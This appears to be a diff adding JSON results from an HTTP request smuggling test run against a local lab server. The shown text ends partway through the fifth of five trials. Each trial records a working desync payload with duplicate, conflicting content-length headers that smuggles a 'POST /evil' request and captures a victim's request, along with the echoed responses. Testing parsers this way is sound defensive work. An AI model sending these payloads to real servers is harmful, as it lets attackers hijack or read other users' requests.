@@ -1,0 +1,643 @@
+{
+  "baseline": {
+    "ok": true,
+    "request_b64": "R0VUIC9iYXNlbGluZSBIVFRQLzEuMQ0KaG9zdDogbGFiDQpjb25uZWN0aW9uOiBjbG9zZQ0KDQo=",
+    "request_len": 56,
+    "request_sha256": "0c5b8811011751ece71021192c0dec8611c564c310c6fd9206bf428aa311eb32",
+    "response": {
+      "body_text": "{\"headers\":[[\"aG9zdA==\",\"bGFi\"]],\"method\":\"R0VU\",\"version\":\"MS4x\",\"uri\":\"L2Jhc2VsaW5l\",\"body\":\"\",\"peer_addr\":\"192.168.128.4\",\"peer_port\":49970}",
+      "echo": {
+        "body": "",
+        "headers": [
+          [
+            "host",
+            "lab"
+          ]
+        ],
+        "method": "GET",
+        "peer_addr": "192.168.128.4",
+        "peer_port": 49970,
+        "uri": "/baseline",
+        "version": "1.1"
+      },
+      "headers": {
+        "connection": [
+          "close"
+        ],
+        "content-length": [
+          "143"
+        ],
+        "date": [
+          "Mon, 14 Dec 2026 20:32:07 GMT"
+        ],
+        "server": [
+          "WEBrick/1.8.1 (Ruby/3.3.14/2026-11-19)"
+        ]
+      },
+      "status": 200,
+      "status_line": "HTTP/1.1 200 OK"
+    },
+    "response_b64": "SFRUUC8xLjEgMjAwIE9LDQpzZXJ2ZXI6IFdFQnJpY2svMS44LjEgKFJ1YnkvMy4zLjE0LzIwMjYtMTEtMTkpDQpkYXRlOiBNb24sIDE0IERlYyAyMDI2IDIwOjMyOjA3IEdNVA0KY29udGVudC1sZW5ndGg6IDE0Mw0KY29ubmVjdGlvbjogY2xvc2UNCg0KeyJoZWFkZXJzIjpbWyJhRzl6ZEE9PSIsImJHRmkiXV0sIm1ldGhvZCI6IlIwVlUiLCJ2ZXJzaW9uIjoiTVM0eCIsInVyaSI6IkwySmhjMlZzYVc1bCIsImJvZHkiOiIiLCJwZWVyX2FkZHIiOiIxOTIuMTY4LjEyOC40IiwicGVlcl9wb3J0Ijo0OTk3MH0=",
+    "response_len": 287,
+    "response_sha256": "3162b0c3afcb5a7e58bf8df02bc2053f77afe99b2cf24a7b5d076197956a5cc8"
+  },
+  "delay_ms": 20.0,
+  "generated_at_utc": "2026-12-14T20:32:08.400065+00:00",
+  "label": "vuln-vuln",
+  "mode": "positive",
+  "schema": 1,
+  "summary": {
+    "all_expected": true,
+    "backend_peer_port_same": 5,
+    "cross_user_observed": 5,
+    "expectation_met": 5,
+    "trials": 5
+  },
+  "target": {
+    "host": "127.0.0.1",
+    "port": 18223
+  },
+  "timeout_s": 2.0,
+  "trials": [
+    {
+      "attacker": {
+        "closed": false,
+        "elapsed_ms": 45.523,
+        "local_port": 58646,
+        "request_b64": "R0VUIC9vdXRlci10MCBIVFRQLzEuMQ0KaG9zdDogbGFiDQpjb250ZW50LWxlbmd0aDogDQpjb250ZW50LWxlbmd0aDogNTcNCg0KUE9TVCAvZXZpbC10MCBIVFRQLzEuMQ0KaG9zdDogbGFiDQpjb250ZW50LWxlbmd0aDogMzgNCg0K",
+        "request_escaped": "GET /outer-t0 HTTP/1.1\r\nhost: lab\r\ncontent-length: \r\ncontent-length: 57\r\n\r\nPOST /evil-t0 HTTP/1.1\r\nhost: lab\r\ncontent-length: 38\r\n\r\n",
+        "request_len": 132,
+        "request_sha256": "60c59b1c4aa3c006e249e46b5ed0d082c2b591df5d273d9b12aebcc4c7bdf956",
+        "response": {
+          "body_text": "{\"headers\":[[\"aG9zdA==\",\"bGFi\"],[\"Y29udGVudC1sZW5ndGg=\",\"\"],[\"Y29udGVudC1sZW5ndGg=\",\"NTc=\"]],\"method\":\"R0VU\",\"version\":\"MS4x\",\"uri\":\"L291dGVyLXQw\",\"body\":\"\",\"peer_addr\":\"192.168.128.4\",\"peer_port\":49970}",
+          "echo": {
+            "body": "",
+            "headers": [
+              [
+                "host",
+                "lab"
+              ],
+              [
+                "content-length",
+                ""
+              ],
+              [
+                "content-length",
+                "57"
+              ]
+            ],
+            "method": "GET",
+            "peer_addr": "192.168.128.4",
+            "peer_port": 49970,
+            "uri": "/outer-t0",
+            "version": "1.1"
+          },
+          "headers": {
+            "content-length": [
+              "203"
+            ],
+            "date": [
+              "Mon, 14 Dec 2026 20:32:07 GMT"
+            ],
+            "server": [
+              "WEBrick/1.8.1 (Ruby/3.3.14/2026-11-19)"
+            ]
+          },
+          "status": 200,
+          "status_line": "HTTP/1.1 200 OK"
+        },
+        "response_b64": "SFRUUC8xLjEgMjAwIE9LDQpzZXJ2ZXI6IFdFQnJpY2svMS44LjEgKFJ1YnkvMy4zLjE0LzIwMjYtMTEtMTkpDQpkYXRlOiBNb24sIDE0IERlYyAyMDI2IDIwOjMyOjA3IEdNVA0KY29udGVudC1sZW5ndGg6IDIwMw0KDQp7ImhlYWRlcnMiOltbImFHOXpkQT09IiwiYkdGaSJdLFsiWTI5dWRHVnVkQzFzWlc1bmRHZz0iLCIiXSxbIlkyOXVkR1Z1ZEMxc1pXNW5kR2c9IiwiTlRjPSJdXSwibWV0aG9kIjoiUjBWVSIsInZlcnNpb24iOiJNUzR4IiwidXJpIjoiTDI5MWRHVnlMWFF3IiwiYm9keSI6IiIsInBlZXJfYWRkciI6IjE5Mi4xNjguMTI4LjQiLCJwZWVyX3BvcnQiOjQ5OTcwfQ==",
+        "response_len": 328,
+        "response_sha256": "9e261a9d92e5ddf357a949ad5ad48ada3d2b90bc175a7c49fec0bbe114f59cab"
+      },
+      "checks": {
+        "attacker_outer_ok": true,
+        "backend_peer_port_same": true,
+        "cross_user_effect": true,
+        "separate_frontend_connections": true,
+        "victim_clean": false,
+        "victim_poisoned": true
+      },
+      "expectation_met": true,
+      "expected_inputs": {
+        "forwarded_victim_request_escaped": "GET /victim-t0 HTTP/1.1\r\nhost: lab\r\n\r\n",
+        "forwarded_victim_request_len": 38,
+        "smuggled_headers_len": 57
+      },
+      "trial": "t0",
+      "victim": {
+        "closed": false,
+        "elapsed_ms": 44.023,
+        "local_port": 58648,
+        "request_b64": "R0VUIC92aWN0aW0tdDAgSFRUUC8xLjENCmhvc3Q6IGxhYg0KY29ubmVjdGlvbjogY2xvc2UNCg0K",
+        "request_escaped": "GET /victim-t0 HTTP/1.1\r\nhost: lab\r\nconnection: close\r\n\r\n",
+        "request_len": 57,
+        "request_sha256": "89e8054cfbe48d3297f2eb729befa1bdcc97a22e2783622fb5d106cf71e3f899",
+        "response": {
+          "body_text": "{\"headers\":[[\"aG9zdA==\",\"bGFi\"],[\"Y29udGVudC1sZW5ndGg=\",\"Mzg=\"]],\"method\":\"UE9TVA==\",\"version\":\"MS4x\",\"uri\":\"L2V2aWwtdDA=\",\"body\":\"R0VUIC92aWN0aW0tdDAgSFRUUC8xLjENCmhvc3Q6IGxhYg0KDQo=\",\"peer_addr\":\"192.168.128.4\",\"peer_port\":49970}",
+          "echo": {
+            "body": "GET /victim-t0 HTTP/1.1\r\nhost: lab\r\n\r\n",
+            "headers": [
+              [
+                "host",
+                "lab"
+              ],
+              [
+                "content-length",
+                "38"
+              ]
+            ],
+            "method": "POST",
+            "peer_addr": "192.168.128.4",
+            "peer_port": 49970,
+            "uri": "/evil-t0",
+            "version": "1.1"
+          },
+          "headers": {
+            "connection": [
+              "close"
+            ],
+            "content-length": [
+              "231"
+            ],
+            "date": [
+              "Mon, 14 Dec 2026 20:32:07 GMT"
+            ],
+            "server": [
+              "WEBrick/1.8.1 (Ruby/3.3.14/2026-11-19)"
+            ]
+          },
+          "status": 200,
+          "status_line": "HTTP/1.1 200 OK"
+        },
+        "response_b64": "SFRUUC8xLjEgMjAwIE9LDQpzZXJ2ZXI6IFdFQnJpY2svMS44LjEgKFJ1YnkvMy4zLjE0LzIwMjYtMTEtMTkpDQpkYXRlOiBNb24sIDE0IERlYyAyMDI2IDIwOjMyOjA3IEdNVA0KY29udGVudC1sZW5ndGg6IDIzMQ0KY29ubmVjdGlvbjogY2xvc2UNCg0KeyJoZWFkZXJzIjpbWyJhRzl6ZEE9PSIsImJHRmkiXSxbIlkyOXVkR1Z1ZEMxc1pXNW5kR2c9IiwiTXpnPSJdXSwibWV0aG9kIjoiVUU5VFZBPT0iLCJ2ZXJzaW9uIjoiTVM0eCIsInVyaSI6IkwyVjJhV3d0ZERBPSIsImJvZHkiOiJSMFZVSUM5MmFXTjBhVzB0ZERBZ1NGUlVVQzh4TGpFTkNtaHZjM1E2SUd4aFlnMEtEUW89IiwicGVlcl9hZGRyIjoiMTkyLjE2OC4xMjguNCIsInBlZXJfcG9ydCI6NDk5NzB9",
+        "response_len": 375,
+        "response_sha256": "e1ddf624be3b98ed501895def3e8c3f5b5d5631f4d71b71fc55e8d1b99168319"
+      }
+    },
+    {
+      "attacker": {
+        "closed": false,
+        "elapsed_ms": 43.382,
+        "local_port": 58658,
+        "request_b64": "R0VUIC9vdXRlci10MSBIVFRQLzEuMQ0KaG9zdDogbGFiDQpjb250ZW50LWxlbmd0aDogDQpjb250ZW50LWxlbmd0aDogNTcNCg0KUE9TVCAvZXZpbC10MSBIVFRQLzEuMQ0KaG9zdDogbGFiDQpjb250ZW50LWxlbmd0aDogMzgNCg0K",
+        "request_escaped": "GET /outer-t1 HTTP/1.1\r\nhost: lab\r\ncontent-length: \r\ncontent-length: 57\r\n\r\nPOST /evil-t1 HTTP/1.1\r\nhost: lab\r\ncontent-length: 38\r\n\r\n",
+        "request_len": 132,
+        "request_sha256": "88c103d11e7bdd051e0fadd8de0008847e2f67b70b0252a0a4cc939f6627e999",
+        "response": {
+          "body_text": "{\"headers\":[[\"aG9zdA==\",\"bGFi\"],[\"Y29udGVudC1sZW5ndGg=\",\"\"],[\"Y29udGVudC1sZW5ndGg=\",\"NTc=\"]],\"method\":\"R0VU\",\"version\":\"MS4x\",\"uri\":\"L291dGVyLXQx\",\"body\":\"\",\"peer_addr\":\"192.168.128.4\",\"peer_port\":49970}",
+          "echo": {
+            "body": "",
+            "headers": [
+              [
+                "host",
+                "lab"
+              ],
+              [
+                "content-length",
+                ""
+              ],
+              [
+                "content-length",
+                "57"
+              ]
+            ],
+            "method": "GET",
+            "peer_addr": "192.168.128.4",
+            "peer_port": 49970,
+            "uri": "/outer-t1",
+            "version": "1.1"
+          },
+          "headers": {
+            "content-length": [
+              "203"
+            ],
+            "date": [
+              "Mon, 14 Dec 2026 20:32:07 GMT"
+            ],
+            "server": [
+              "WEBrick/1.8.1 (Ruby/3.3.14/2026-11-19)"
+            ]
+          },
+          "status": 200,
+          "status_line": "HTTP/1.1 200 OK"
+        },
+        "response_b64": "SFRUUC8xLjEgMjAwIE9LDQpzZXJ2ZXI6IFdFQnJpY2svMS44LjEgKFJ1YnkvMy4zLjE0LzIwMjYtMTEtMTkpDQpkYXRlOiBNb24sIDE0IERlYyAyMDI2IDIwOjMyOjA3IEdNVA0KY29udGVudC1sZW5ndGg6IDIwMw0KDQp7ImhlYWRlcnMiOltbImFHOXpkQT09IiwiYkdGaSJdLFsiWTI5dWRHVnVkQzFzWlc1bmRHZz0iLCIiXSxbIlkyOXVkR1Z1ZEMxc1pXNW5kR2c9IiwiTlRjPSJdXSwibWV0aG9kIjoiUjBWVSIsInZlcnNpb24iOiJNUzR4IiwidXJpIjoiTDI5MWRHVnlMWFF4IiwiYm9keSI6IiIsInBlZXJfYWRkciI6IjE5Mi4xNjguMTI4LjQiLCJwZWVyX3BvcnQiOjQ5OTcwfQ==",
+        "response_len": 328,
+        "response_sha256": "fa1d4da4cebeef8c2065170dc8c7961387e2b430b946ea342f78238105cc11eb"
+      },
+      "checks": {
+        "attacker_outer_ok": true,
+        "backend_peer_port_same": true,
+        "cross_user_effect": true,
+        "separate_frontend_connections": true,
+        "victim_clean": false,
+        "victim_poisoned": true
+      },
+      "expectation_met": true,
+      "expected_inputs": {
+        "forwarded_victim_request_escaped": "GET /victim-t1 HTTP/1.1\r\nhost: lab\r\n\r\n",
+        "forwarded_victim_request_len": 38,
+        "smuggled_headers_len": 57
+      },
+      "trial": "t1",
+      "victim": {
+        "closed": false,
+        "elapsed_ms": 43.9,
+        "local_port": 58674,
+        "request_b64": "R0VUIC92aWN0aW0tdDEgSFRUUC8xLjENCmhvc3Q6IGxhYg0KY29ubmVjdGlvbjogY2xvc2UNCg0K",
+        "request_escaped": "GET /victim-t1 HTTP/1.1\r\nhost: lab\r\nconnection: close\r\n\r\n",
+        "request_len": 57,
+        "request_sha256": "fd041153fb4bfbfc95af39109ab8245322cae4e7c1a488495b97544378e318cc",
+        "response": {
+          "body_text": "{\"headers\":[[\"aG9zdA==\",\"bGFi\"],[\"Y29udGVudC1sZW5ndGg=\",\"Mzg=\"]],\"method\":\"UE9TVA==\",\"version\":\"MS4x\",\"uri\":\"L2V2aWwtdDE=\",\"body\":\"R0VUIC92aWN0aW0tdDEgSFRUUC8xLjENCmhvc3Q6IGxhYg0KDQo=\",\"peer_addr\":\"192.168.128.4\",\"peer_port\":49970}",
+          "echo": {
+            "body": "GET /victim-t1 HTTP/1.1\r\nhost: lab\r\n\r\n",
+            "headers": [
+              [
+                "host",
+                "lab"
+              ],
+              [
+                "content-length",
+                "38"
+              ]
+            ],
+            "method": "POST",
+            "peer_addr": "192.168.128.4",
+            "peer_port": 49970,
+            "uri": "/evil-t1",
+            "version": "1.1"
+          },
+          "headers": {
+            "connection": [
+              "close"
+            ],
+            "content-length": [
+              "231"
+            ],
+            "date": [
+              "Mon, 14 Dec 2026 20:32:08 GMT"
+            ],
+            "server": [
+              "WEBrick/1.8.1 (Ruby/3.3.14/2026-11-19)"
+            ]
+          },
+          "status": 200,
+          "status_line": "HTTP/1.1 200 OK"
+        },
+        "response_b64": "SFRUUC8xLjEgMjAwIE9LDQpzZXJ2ZXI6IFdFQnJpY2svMS44LjEgKFJ1YnkvMy4zLjE0LzIwMjYtMTEtMTkpDQpkYXRlOiBNb24sIDE0IERlYyAyMDI2IDIwOjMyOjA4IEdNVA0KY29udGVudC1sZW5ndGg6IDIzMQ0KY29ubmVjdGlvbjogY2xvc2UNCg0KeyJoZWFkZXJzIjpbWyJhRzl6ZEE9PSIsImJHRmkiXSxbIlkyOXVkR1Z1ZEMxc1pXNW5kR2c9IiwiTXpnPSJdXSwibWV0aG9kIjoiVUU5VFZBPT0iLCJ2ZXJzaW9uIjoiTVM0eCIsInVyaSI6IkwyVjJhV3d0ZERFPSIsImJvZHkiOiJSMFZVSUM5MmFXTjBhVzB0ZERFZ1NGUlVVQzh4TGpFTkNtaHZjM1E2SUd4aFlnMEtEUW89IiwicGVlcl9hZGRyIjoiMTkyLjE2OC4xMjguNCIsInBlZXJfcG9ydCI6NDk5NzB9",
+        "response_len": 375,
+        "response_sha256": "6f2e9c9e095ca80d517dab81899e0d7c33db2395c40e71448e49b03eb1045613"
+      }
+    },
+    {
+      "attacker": {
+        "closed": false,
+        "elapsed_ms": 43.756,
+        "local_port": 58690,
+        "request_b64": "R0VUIC9vdXRlci10MiBIVFRQLzEuMQ0KaG9zdDogbGFiDQpjb250ZW50LWxlbmd0aDogDQpjb250ZW50LWxlbmd0aDogNTcNCg0KUE9TVCAvZXZpbC10MiBIVFRQLzEuMQ0KaG9zdDogbGFiDQpjb250ZW50LWxlbmd0aDogMzgNCg0K",
+        "request_escaped": "GET /outer-t2 HTTP/1.1\r\nhost: lab\r\ncontent-length: \r\ncontent-length: 57\r\n\r\nPOST /evil-t2 HTTP/1.1\r\nhost: lab\r\ncontent-length: 38\r\n\r\n",
+        "request_len": 132,
+        "request_sha256": "d5b372fd9ac3a930b65e667030fdb9453e72b980014989591232b734a3f148ab",
+        "response": {
+          "body_text": "{\"headers\":[[\"aG9zdA==\",\"bGFi\"],[\"Y29udGVudC1sZW5ndGg=\",\"\"],[\"Y29udGVudC1sZW5ndGg=\",\"NTc=\"]],\"method\":\"R0VU\",\"version\":\"MS4x\",\"uri\":\"L291dGVyLXQy\",\"body\":\"\",\"peer_addr\":\"192.168.128.4\",\"peer_port\":49970}",
+          "echo": {
+            "body": "",
+            "headers": [
+              [
+                "host",
+                "lab"
+              ],
+              [
+                "content-length",
+                ""
+              ],
+              [
+                "content-length",
+                "57"
+              ]
+            ],
+            "method": "GET",
+            "peer_addr": "192.168.128.4",
+            "peer_port": 49970,
+            "uri": "/outer-t2",
+            "version": "1.1"
+          },
+          "headers": {
+            "content-length": [
+              "203"
+            ],
+            "date": [
+              "Mon, 14 Dec 2026 20:32:08 GMT"
+            ],
+            "server": [
+              "WEBrick/1.8.1 (Ruby/3.3.14/2026-11-19)"
+            ]
+          },
+          "status": 200,
+          "status_line": "HTTP/1.1 200 OK"
+        },
+        "response_b64": "SFRUUC8xLjEgMjAwIE9LDQpzZXJ2ZXI6IFdFQnJpY2svMS44LjEgKFJ1YnkvMy4zLjE0LzIwMjYtMTEtMTkpDQpkYXRlOiBNb24sIDE0IERlYyAyMDI2IDIwOjMyOjA4IEdNVA0KY29udGVudC1sZW5ndGg6IDIwMw0KDQp7ImhlYWRlcnMiOltbImFHOXpkQT09IiwiYkdGaSJdLFsiWTI5dWRHVnVkQzFzWlc1bmRHZz0iLCIiXSxbIlkyOXVkR1Z1ZEMxc1pXNW5kR2c9IiwiTlRjPSJdXSwibWV0aG9kIjoiUjBWVSIsInZlcnNpb24iOiJNUzR4IiwidXJpIjoiTDI5MWRHVnlMWFF5IiwiYm9keSI6IiIsInBlZXJfYWRkciI6IjE5Mi4xNjguMTI4LjQiLCJwZWVyX3BvcnQiOjQ5OTcwfQ==",
+        "response_len": 328,
+        "response_sha256": "6ed23951f302eaa23283dad91e4c3f9e2742c7cd25624af0d5ddfccd63d80a3f"
+      },
+      "checks": {
+        "attacker_outer_ok": true,
+        "backend_peer_port_same": true,
+        "cross_user_effect": true,
+        "separate_frontend_connections": true,
+        "victim_clean": false,
+        "victim_poisoned": true
+      },
+      "expectation_met": true,
+      "expected_inputs": {
+        "forwarded_victim_request_escaped": "GET /victim-t2 HTTP/1.1\r\nhost: lab\r\n\r\n",
+        "forwarded_victim_request_len": 38,
+        "smuggled_headers_len": 57
+      },
+      "trial": "t2",
+      "victim": {
+        "closed": false,
+        "elapsed_ms": 43.765,
+        "local_port": 58692,
+        "request_b64": "R0VUIC92aWN0aW0tdDIgSFRUUC8xLjENCmhvc3Q6IGxhYg0KY29ubmVjdGlvbjogY2xvc2UNCg0K",
+        "request_escaped": "GET /victim-t2 HTTP/1.1\r\nhost: lab\r\nconnection: close\r\n\r\n",
+        "request_len": 57,
+        "request_sha256": "da09338a35020aaa123abca3201ab942f39e676c3bf3fb928ade7ce6da8455f1",
+        "response": {
+          "body_text": "{\"headers\":[[\"aG9zdA==\",\"bGFi\"],[\"Y29udGVudC1sZW5ndGg=\",\"Mzg=\"]],\"method\":\"UE9TVA==\",\"version\":\"MS4x\",\"uri\":\"L2V2aWwtdDI=\",\"body\":\"R0VUIC92aWN0aW0tdDIgSFRUUC8xLjENCmhvc3Q6IGxhYg0KDQo=\",\"peer_addr\":\"192.168.128.4\",\"peer_port\":49970}",
+          "echo": {
+            "body": "GET /victim-t2 HTTP/1.1\r\nhost: lab\r\n\r\n",
+            "headers": [
+              [
+                "host",
+                "lab"
+              ],
+              [
+                "content-length",
+                "38"
+              ]
+            ],
+            "method": "POST",
+            "peer_addr": "192.168.128.4",
+            "peer_port": 49970,
+            "uri": "/evil-t2",
+            "version": "1.1"
+          },
+          "headers": {
+            "connection": [
+              "close"
+            ],
+            "content-length": [
+              "231"
+            ],
+            "date": [
+              "Mon, 14 Dec 2026 20:32:08 GMT"
+            ],
+            "server": [
+              "WEBrick/1.8.1 (Ruby/3.3.14/2026-11-19)"
+            ]
+          },
+          "status": 200,
+          "status_line": "HTTP/1.1 200 OK"
+        },
+        "response_b64": "SFRUUC8xLjEgMjAwIE9LDQpzZXJ2ZXI6IFdFQnJpY2svMS44LjEgKFJ1YnkvMy4zLjE0LzIwMjYtMTEtMTkpDQpkYXRlOiBNb24sIDE0IERlYyAyMDI2IDIwOjMyOjA4IEdNVA0KY29udGVudC1sZW5ndGg6IDIzMQ0KY29ubmVjdGlvbjogY2xvc2UNCg0KeyJoZWFkZXJzIjpbWyJhRzl6ZEE9PSIsImJHRmkiXSxbIlkyOXVkR1Z1ZEMxc1pXNW5kR2c9IiwiTXpnPSJdXSwibWV0aG9kIjoiVUU5VFZBPT0iLCJ2ZXJzaW9uIjoiTVM0eCIsInVyaSI6IkwyVjJhV3d0ZERJPSIsImJvZHkiOiJSMFZVSUM5MmFXTjBhVzB0ZERJZ1NGUlVVQzh4TGpFTkNtaHZjM1E2SUd4aFlnMEtEUW89IiwicGVlcl9hZGRyIjoiMTkyLjE2OC4xMjguNCIsInBlZXJfcG9ydCI6NDk5NzB9",
+        "response_len": 375,
+        "response_sha256": "60a71298f27c27637e0894ad174a7da2254576491f9bae91c64a2c8f818053f7"
+      }
+    },
+    {
+      "attacker": {
+        "closed": false,
+        "elapsed_ms": 43.957,
+        "local_port": 58706,
+        "request_b64": "R0VUIC9vdXRlci10MyBIVFRQLzEuMQ0KaG9zdDogbGFiDQpjb250ZW50LWxlbmd0aDogDQpjb250ZW50LWxlbmd0aDogNTcNCg0KUE9TVCAvZXZpbC10MyBIVFRQLzEuMQ0KaG9zdDogbGFiDQpjb250ZW50LWxlbmd0aDogMzgNCg0K",
+        "request_escaped": "GET /outer-t3 HTTP/1.1\r\nhost: lab\r\ncontent-length: \r\ncontent-length: 57\r\n\r\nPOST /evil-t3 HTTP/1.1\r\nhost: lab\r\ncontent-length: 38\r\n\r\n",
+        "request_len": 132,
+        "request_sha256": "9c182ba13c945180953e30202bcb6d67d2d885865897bb6b50c5c08c72d9f59d",
+        "response": {
+          "body_text": "{\"headers\":[[\"aG9zdA==\",\"bGFi\"],[\"Y29udGVudC1sZW5ndGg=\",\"\"],[\"Y29udGVudC1sZW5ndGg=\",\"NTc=\"]],\"method\":\"R0VU\",\"version\":\"MS4x\",\"uri\":\"L291dGVyLXQz\",\"body\":\"\",\"peer_addr\":\"192.168.128.4\",\"peer_port\":49970}",
+          "echo": {
+            "body": "",
+            "headers": [
+              [
+                "host",
+                "lab"
+              ],
+              [
+                "content-length",
+                ""
+              ],
+              [
+                "content-length",
+                "57"
+              ]
+            ],
+            "method": "GET",
+            "peer_addr": "192.168.128.4",
+            "peer_port": 49970,
+            "uri": "/outer-t3",
+            "version": "1.1"
+          },
+          "headers": {
+            "content-length": [
+              "203"
+            ],
+            "date": [
+              "Mon, 14 Dec 2026 20:32:08 GMT"
+            ],
+            "server": [
+              "WEBrick/1.8.1 (Ruby/3.3.14/2026-11-19)"
+            ]
+          },
+          "status": 200,
+          "status_line": "HTTP/1.1 200 OK"
+        },
+        "response_b64": "SFRUUC8xLjEgMjAwIE9LDQpzZXJ2ZXI6IFdFQnJpY2svMS44LjEgKFJ1YnkvMy4zLjE0LzIwMjYtMTEtMTkpDQpkYXRlOiBNb24sIDE0IERlYyAyMDI2IDIwOjMyOjA4IEdNVA0KY29udGVudC1sZW5ndGg6IDIwMw0KDQp7ImhlYWRlcnMiOltbImFHOXpkQT09IiwiYkdGaSJdLFsiWTI5dWRHVnVkQzFzWlc1bmRHZz0iLCIiXSxbIlkyOXVkR1Z1ZEMxc1pXNW5kR2c9IiwiTlRjPSJdXSwibWV0aG9kIjoiUjBWVSIsInZlcnNpb24iOiJNUzR4IiwidXJpIjoiTDI5MWRHVnlMWFF6IiwiYm9keSI6IiIsInBlZXJfYWRkciI6IjE5Mi4xNjguMTI4LjQiLCJwZWVyX3BvcnQiOjQ5OTcwfQ==",
+        "response_len": 328,
+        "response_sha256": "ea06a9a423ae3b2543617c3cf262c7bbbaf318f7c81f29aff3044459542ac17e"
+      },
+      "checks": {
+        "attacker_outer_ok": true,
+        "backend_peer_port_same": true,
+        "cross_user_effect": true,
+        "separate_frontend_connections": true,
+        "victim_clean": false,
+        "victim_poisoned": true
+      },
+      "expectation_met": true,
+      "expected_inputs": {
+        "forwarded_victim_request_escaped": "GET /victim-t3 HTTP/1.1\r\nhost: lab\r\n\r\n",
+        "forwarded_victim_request_len": 38,
+        "smuggled_headers_len": 57
+      },
+      "trial": "t3",
+      "victim": {
+        "closed": false,
+        "elapsed_ms": 43.77,
+        "local_port": 58716,
+        "request_b64": "R0VUIC92aWN0aW0tdDMgSFRUUC8xLjENCmhvc3Q6IGxhYg0KY29ubmVjdGlvbjogY2xvc2UNCg0K",
+        "request_escaped": "GET /victim-t3 HTTP/1.1\r\nhost: lab\r\nconnection: close\r\n\r\n",
+        "request_len": 57,
+        "request_sha256": "68ee61fd2be16a315d2da4034ca01049c06ae37964f06459325371248d369673",
+        "response": {
+          "body_text": "{\"headers\":[[\"aG9zdA==\",\"bGFi\"],[\"Y29udGVudC1sZW5ndGg=\",\"Mzg=\"]],\"method\":\"UE9TVA==\",\"version\":\"MS4x\",\"uri\":\"L2V2aWwtdDM=\",\"body\":\"R0VUIC92aWN0aW0tdDMgSFRUUC8xLjENCmhvc3Q6IGxhYg0KDQo=\",\"peer_addr\":\"192.168.128.4\",\"peer_port\":49970}",
+          "echo": {
+            "body": "GET /victim-t3 HTTP/1.1\r\nhost: lab\r\n\r\n",
+            "headers": [
+              [
+                "host",
+                "lab"
+              ],
+              [
+                "content-length",
+                "38"
+              ]
+            ],
+            "method": "POST",
+            "peer_addr": "192.168.128.4",
+            "peer_port": 49970,
+            "uri": "/evil-t3",
+            "version": "1.1"
+          },
+          "headers": {
+            "connection": [
+              "close"
+            ],
+            "content-length": [
+              "231"
+            ],
+            "date": [
+              "Mon, 14 Dec 2026 20:32:08 GMT"
+            ],
+            "server": [
+              "WEBrick/1.8.1 (Ruby/3.3.14/2026-11-19)"
+            ]
+          },
+          "status": 200,
+          "status_line": "HTTP/1.1 200 OK"
+        },
+        "response_b64": "SFRUUC8xLjEgMjAwIE9LDQpzZXJ2ZXI6IFdFQnJpY2svMS44LjEgKFJ1YnkvMy4zLjE0LzIwMjYtMTEtMTkpDQpkYXRlOiBNb24sIDE0IERlYyAyMDI2IDIwOjMyOjA4IEdNVA0KY29udGVudC1sZW5ndGg6IDIzMQ0KY29ubmVjdGlvbjogY2xvc2UNCg0KeyJoZWFkZXJzIjpbWyJhRzl6ZEE9PSIsImJHRmkiXSxbIlkyOXVkR1Z1ZEMxc1pXNW5kR2c9IiwiTXpnPSJdXSwibWV0aG9kIjoiVUU5VFZBPT0iLCJ2ZXJzaW9uIjoiTVM0eCIsInVyaSI6IkwyVjJhV3d0ZERNPSIsImJvZHkiOiJSMFZVSUM5MmFXTjBhVzB0ZERNZ1NGUlVVQzh4TGpFTkNtaHZjM1E2SUd4aFlnMEtEUW89IiwicGVlcl9hZGRyIjoiMTkyLjE2OC4xMjguNCIsInBlZXJfcG9ydCI6NDk5NzB9",
+        "response_len": 375,
+        "response_sha256": "a96c908933036e4701733ca8a218f4c084f77386f694446a294aed61e4712fd2"
+      }
+    },
+    {
+      "attacker": {
+        "closed": false,
+        "elapsed_ms": 43.779,
+        "local_port": 58724,
+        "request_b64": "R0VUIC9vdXRlci10NCBIVFRQLzEuMQ0KaG9zdDogbGFiDQpjb250ZW50LWxlbmd0aDogDQpjb250ZW50LWxlbmd0aDogNTcNCg0KUE9TVCAvZXZpbC10NCBIVFRQLzEuMQ0KaG9zdDogbGFiDQpjb250ZW50LWxlbmd0aDogMzgNCg0K",
+        "request_escaped": "GET /outer-t4 HTTP/1.1\r\nhost: lab\r\ncontent-length: \r\ncontent-length: 57\r\n\r\nPOST /evil-t4 HTTP/1.1\r\nhost: lab\r\ncontent-length: 38\r\n\r\n",
+        "request_len": 132,
+        "request_sha256": "60db5ad25b483c1fee09966b10e39d51ea1813b4de3c6150a7df3a6145984b57",
+        "response": {
+          "body_text": "{\"headers\":[[\"aG9zdA==\",\"bGFi\"],[\"Y29udGVudC1sZW5ndGg=\",\"\"],[\"Y29udGVudC1sZW5ndGg=\",\"NTc=\"]],\"method\":\"R0VU\",\"version\":\"MS4x\",\"uri\":\"L291dGVyLXQ0\",\"body\":\"\",\"peer_addr\":\"192.168.128.4\",\"peer_port\":49970}",
+          "echo": {
+            "body": "",
+            "headers": [
+              [
+                "host",
+                "lab"
+              ],
+              [
+                "content-length",
+                ""
+              ],
+              [
+                "content-length",
+                "57"
+              ]
+            ],
+            "method": "GET",
+            "peer_addr": "192.168.128.4",
+            "peer_port": 49970,
+            "uri": "/outer-t4",
+            "version": "1.1"
+          },
+          "headers": {
+            "content-length": [
+              "203"
+            ],
+            "date": [
+              "Mon, 14 Dec 2026 20:32:08 GMT"
+            ],
+            "server": [
+              "WEBrick/1.8.1 (Ruby/3.3.14/2026-11-19)"
+            ]
+          },
+          "status": 200,
+          "status_line": "HTTP/1.1 200 OK"
+        },
+        "response_b64": "SFRUUC8xLjEgMjAwIE9LDQpzZXJ2ZXI6IFdFQnJpY2svMS44LjEgKFJ1YnkvMy4zLjE0LzIwMjYtMTEtMTkpDQpkYXRlOiBNb24sIDE0IERlYyAyMDI2IDIwOjMyOjA4IEdNVA0KY29udGVudC1sZW5ndGg6IDIwMw0KDQp7ImhlYWRlcnMiOltbImFHOXpkQT09IiwiYkdGaSJdLFsiWTI5dWRHVnVkQzFzWlc1bmRHZz0iLCIiXSxbIlkyOXVkR1Z1ZEMxc1pXNW5kR2c9IiwiTlRjPSJdXSwibWV0aG9kIjoiUjBWVSIsInZlcnNpb24iOiJNUzR4IiwidXJpIjoiTDI5MWRHVnlMWFEwIiwiYm9keSI6IiIsInBlZXJfYWRkciI6IjE5Mi4xNjguMTI4LjQiLCJwZWVyX3BvcnQiOjQ5OTcwfQ==",
+        "response_len": 328,
+        "response_sha256": "5dc36ecba4a306ce60acc64cabfbd5d8b8abc764cd231745e7d85f259a8b1d18"
+      },
+      "checks": {
+        "attacker_outer_ok": true,
